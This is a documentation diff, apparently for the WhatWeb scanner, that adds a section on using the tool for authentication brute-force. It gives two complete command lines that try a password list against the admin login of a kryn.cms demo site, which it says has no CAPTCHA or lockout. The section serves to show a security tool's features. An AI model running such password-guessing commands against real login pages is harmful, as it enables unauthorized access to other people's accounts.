@@ -213,6 +213,17 @@ $ ./whatweb -a 1 example.com --log-mongo-host localhost --log-mongo-database sca
 Vulnerability Scanning
 ------------------------------
 
+**Authentication Bruteforce**
+
+Using `--custom-plugin` in combination with `--url-pattern` and `-i` works in authentication bruteforce attacks. Limited to HTTP GET.
+
+kryn.cms has no CAPTCHA nor lockout. It is vulnerable to authentication brute force as a result. In this example the `--custom-plugin` argument defines a regex match which detects the json returned by a valid login. Note that the special characters are escaped for command-line input.
+
+![./whatweb --url-pattern http://demo.kryn.org/admin/user:login/json:1?username=admin\\&passwd=%insert% --custom-plugin "{:string=>/username\":\"([^\"]+)\"/}" -i list](http://itsecuritysolutions.org/img/kryn.cms.png)
+
+Note that this type of attack would also work by writing a regex match for the login failure message and parsing the results to fgrep like so:
+
+![./whatweb --url-pattern http://demo.kryn.org/admin/user:login/json:1?username=admin\&passwd=%insert% --custom-plugin "{:string=>/^0\$/}" -i list | fgrep -v "Custom-Plugin"](http://itsecuritysolutions.org/img/kryn.cms.2.png)
 
 **Information Disclosure Scanning**
 
